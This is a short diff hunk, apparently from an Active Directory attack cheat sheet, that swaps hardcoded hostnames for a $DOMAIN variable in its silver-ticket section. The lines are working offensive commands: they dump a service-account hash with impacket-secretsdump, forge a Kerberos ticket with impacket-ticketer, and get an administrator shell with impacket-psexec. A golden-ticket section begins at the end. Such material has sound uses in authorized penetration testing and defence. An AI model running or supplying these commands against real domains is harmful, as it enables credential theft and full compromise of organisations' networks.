@@ -452,9 +452,9 @@ impacket-psexec $DOMAIN/user@DC -no-pass -k
 #   Domain SID: impacket-lookupsid $DOMAIN/user@$TARGET | grep "Domain SID"
 #   Service-account hash: impacket-secretsdump $DOMAIN/admin@$IP -just-dc-user &lt;service-account&gt;
 #   (replace SERVICEHASH with that hash, S-1-5-21-xxx with the real SID)
-impacket-ticketer -nthash SERVICEHASH -domain-sid S-1-5-21-xxx -domain $DOMAIN -spn cifs/server.domain.com administrator
+impacket-ticketer -nthash SERVICEHASH -domain-sid S-1-5-21-xxx -domain $DOMAIN -spn cifs/server.$DOMAIN administrator
 export KRB5CCNAME=administrator.ccache
-impacket-psexec $DOMAIN/administrator@server.domain.com -no-pass -k
+impacket-psexec $DOMAIN/administrator@server.$DOMAIN -no-pass -k
 
 # ── GOLDEN TICKET ──
 # Requires: KRBTGT hash + Domain SID
